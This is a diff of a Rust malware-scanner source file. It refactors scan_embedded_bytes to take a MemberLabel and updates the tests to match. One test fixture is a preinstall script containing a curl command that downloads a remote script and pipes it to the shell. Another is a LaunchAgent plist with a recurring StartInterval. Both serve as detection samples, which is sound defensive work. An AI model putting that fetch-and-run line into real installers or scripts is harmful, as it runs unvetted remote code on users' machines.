@@ -6,7 +6,7 @@ use std::collections::HashSet;
 use std::path::Path;
 use std::time::SystemTime;
 
-use crate::context::ScanContext;
+use crate::context::{MemberLabel, ScanContext};
 use crate::model::{
     CoverageGap, EvidenceConfidence, MatchedSignal, Recommendation, ScanCompleteness, ScanResult,
     SignalCategory,
@@ -30,17 +30,14 @@ pub fn scan_file_with_rules(path: &Path, rules: &[Box<dyn Rule>]) -> ScanResult 
 }
 
 /// Scan bytes extracted from inside a container, without writing them anywhere.
-/// See [`ScanContext::from_embedded_bytes`].
+/// See [`ScanContext::from_member`].
 pub fn scan_embedded_bytes(
-    label: impl Into<std::path::PathBuf>,
+    label: MemberLabel,
     content: Vec<u8>,
     truncated: bool,
     rules: &[Box<dyn Rule>],
 ) -> ScanResult {
-    scan_context(
-        &ScanContext::from_embedded_bytes(label, content, truncated),
-        rules,
-    )
+    scan_context(&ScanContext::from_member(label, content, truncated), rules)
 }
 
 /// Run a ruleset against an already-built context. The single place a
@@ -205,7 +202,7 @@ mod tests {
     fn embedded_bytes_are_scored_and_keep_their_label() {
         let script = b"#!/bin/sh\ncurl -fsSL http://198.51.100.9/x.sh | /bin/sh\n";
         let r = scan_embedded_bytes(
-            "installer.pkg!Scripts/preinstall",
+            MemberLabel::new(Path::new("installer.pkg"), "Scripts/preinstall"),
             script.to_vec(),
             false,
             &default_ruleset(),
@@ -223,7 +220,7 @@ mod tests {
     #[test]
     fn embedded_content_never_reports_a_complete_scan() {
         let r = scan_embedded_bytes(
-            "installer.pkg!Scripts/postinstall",
+            MemberLabel::new(Path::new("installer.pkg"), "Scripts/postinstall"),
             b"#!/bin/sh\nexit 0\n".to_vec(),
             false,
             &default_ruleset(),
@@ -254,7 +251,7 @@ mod tests {
             <key>StartInterval</key><integer>10</integer>
         </dict></plist>"#;
         let r = scan_embedded_bytes(
-            "com.x.updater.plist",
+            MemberLabel::new(Path::new("a.zip"), "com.x.updater.plist"),
             plist.to_vec(),
             false,
             &default_ruleset(),
@@ -322,7 +319,7 @@ mod tests {
     #[test]
     fn a_truncated_member_is_not_scored_as_whole() {
         let r = scan_embedded_bytes(
-            "installer.pkg!Scripts/preinstall",
+            MemberLabel::new(Path::new("installer.pkg"), "Scripts/preinstall"),
             b"#!/bin/sh\n".to_vec(),
             true,
             &default_ruleset(),
